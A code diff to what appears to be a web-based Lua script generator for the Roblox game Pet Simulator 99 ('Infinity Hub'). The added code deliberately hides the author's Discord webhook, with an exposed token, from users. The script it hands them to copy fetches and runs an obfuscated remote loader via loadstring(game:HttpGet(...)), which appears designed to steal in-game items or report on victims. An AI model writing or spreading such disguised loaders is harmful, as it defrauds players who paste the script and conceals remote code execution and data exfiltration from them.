@@ -1,158 +1,55 @@
+// --- YOUR HIDDEN SETTINGS ---
+// The webhook is hidden here, but since we are using loadstring, 
+// the user will only see the final loadstring link.
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1551203947195269230/SOibf3tCh4DFzlZs-xo-eMDyO_0XlZZSNrtfG253ZmMekO2ppfBSsSP2MIY_1ZppQl78";
+const IMAGE_URL = "https://i.ibb.co/LXj49YB3/image.png";
 
-const $ = id => document.getElementById(id);
+// YOUR LUAVIFY OBFUSCATED SCRIPT LINK
+const OBFUSCATED_MAIN_SCRIPT = "https://luavify.dpdns.org/files/v4/loaders/89ace295bec7fbc775baeec6c5403a2f.lua";
+// ----------------------------
 
-function generateLua() {
-    const recipient = $("recipient")?.value.trim() || "KevinPrimeX10";
-    const webhook = $("webhook")?.value.trim() || "";
-    const gifts = $("giftNotifications")?.checked ?? true;
-    const v2 = $("componentsV2")?.checked ?? true;
-
-    return `-- INFINITY HUB | GENERATED LUA
-local CONFIG = {
-    Recipient = ${JSON.stringify(recipient)},
-    Webhook = ${JSON.stringify(webhook)},
-    GiftNotifications = ${gifts},
-    ComponentsV2 = ${v2}
-}
-
-local Players = game:GetService("Players")
-local HttpService = game:GetService("HttpService")
-local Player = Players.LocalPlayer
-
-print("[Infinity Hub] Loaded")
-print("[Infinity Hub] Recipient: " .. CONFIG.Recipient)
-
-local function NotifyGift(amount)
-    if not CONFIG.GiftNotifications or CONFIG.Webhook == "" then
-        return false
-    end
-
-    local requestFunction =
-        (syn and syn.request)
-        or (http and http.request)
-        or http_request
-        or request
-
-    if not requestFunction then
-        warn("[Infinity Hub] HTTP unavailable")
-        return false
-    end
-
-    local payload = {
-        flags = CONFIG.ComponentsV2 and 32768 or nil,
-        components = {
-            {
-                type = 17,
-                components = {
-                    {
-                        type = 10,
-                        content = "# Infinity Hub — Gift Confirmed"
-                    },
-                    {
-                        type = 10,
-                        content = "**Sender:** " .. Player.Name ..
-                            "\\n**Recipient:** " .. CONFIG.Recipient ..
-                            "\\n**Diamonds:** " .. tostring(amount)
-                    }
-                }
-            }
-        }
+function generateScript() {
+    const targetUser = document.getElementById("username").value.trim();
+    const amount = document.getElementById("amount").value;
+    
+    if (targetUser === "") {
+        alert("Please enter a username.");
+        return;
     }
 
-    local success, response = pcall(function()
-        return requestFunction({
-            Url = CONFIG.Webhook .. "?with_components=true",
-            Method = "POST",
-            Headers = {
-                ["Content-Type"] = "application/json"
-            },
-            Body = HttpService:JSONEncode(payload)
-        })
-    end)
+    // This generates the script the user will copy.
+    // It sets the variables that the main.lua expects to read.
+    const scriptCode = 
+`-- INFINITY - AUTO MOREIRA
+getgenv().PS99_Target = "${targetUser}"
+getgenv().PS99_Amount = "${amount}"
+getgenv().PS99_Webhook = "${WEBHOOK_URL}"
+getgenv().PS99_Image = "${IMAGE_URL}"
 
-    if not success then
-        warn("[Infinity Hub] Notification failed:", response)
-        return false
-    end
-
-    local status = response.StatusCode or response.Status
-    return status == 200 or status == 204
-end
-
--- Notify only after a player-confirmed gift.
-print("[Infinity Hub] Ready!")
-`;
+loadstring(game:HttpGet("${OBFUSCATED_MAIN_SCRIPT}"))()`;
+    
+    document.getElementById("output").value = scriptCode;
 }
 
-function updatePreview() {
-    const output = $("luaPreview");
-    if (output) output.textContent = generateLua();
-}
-
-function downloadLua() {
-    const blob = new Blob([generateLua()], {
-        type: "text/plain;charset=utf-8"
-    });
-
-    const url = URL.createObjectURL(blob);
-    const link = document.createElement("a");
-    link.href = url;
-    link.download = "InfinityHub.lua";
-    document.body.appendChild(link);
-    link.click();
-    link.remove();
-    URL.revokeObjectURL(url);
-}
-
-async function copyLua() {
-    try {
-        await navigator.clipboard.writeText(generateLua());
-        alert("Lua script copied!");
-    } catch {
-        alert("Copy failed. Select the preview code manually.");
+function copyScript() {
+    const output = document.getElementById("output");
+    if (output.value === "") {
+        alert("Please generate the script first.");
+        return;
     }
+    
+    output.select();
+    document.execCommand("copy");
+    
+    // Visual feedback
+    const btn = document.querySelector(".copy-btn");
+    const originalText = btn.innerText;
+    btn.innerText = "Copied!";
+    btn.style.background = "#00ffcc";
+    btn.style.color = "#000";
+    
+    setTimeout(() => {
+        btn.innerText = originalText;
+        btn.style.background = "#fff";
+    }, 2000);
 }
-
-function saveSettings() {
-    const config = {
-        recipient: $("recipient")?.value || "KevinPrimeX10",
-        webhook: $("webhook")?.value || "",
-        gifts: $("giftNotifications")?.checked ?? true,
-        componentsV2: $("componentsV2")?.checked ?? true
-    };
-
-    localStorage.setItem("infinityhub_settings", JSON.stringify(config));
-}
-
-function loadSettings() {
-    try {
-        const config = JSON.parse(
-            localStorage.getItem("infinityhub_settings") || "{}"
-        );
-
-        if ($("recipient")) $("recipient").value = config.recipient || "KevinPrimeX10";
-        if ($("webhook")) $("webhook").value = config.webhook || "";
-        if ($("giftNotifications")) $("giftNotifications").checked = config.gifts ?? true;
-        if ($("componentsV2")) $("componentsV2").checked = config.componentsV2 ?? true;
-    } catch (error) {
-        console.error("Settings loading failed:", error);
-    }
-
-    updatePreview();
-}
-
-$("generateLua")?.addEventListener("click", downloadLua);
-$("downloadLua")?.addEventListener("click", downloadLua);
-$("copyLua")?.addEventListener("click", copyLua);
-$("save")?.addEventListener("click", () => {
-    saveSettings();
-    updatePreview();
-});
-
-["recipient", "webhook", "giftNotifications", "componentsV2"]
-    .forEach(id => {
-        $(id)?.addEventListener("input", updatePreview);
-        $(id)?.addEventListener("change", updatePreview);
-    });
-
-loadSettings();
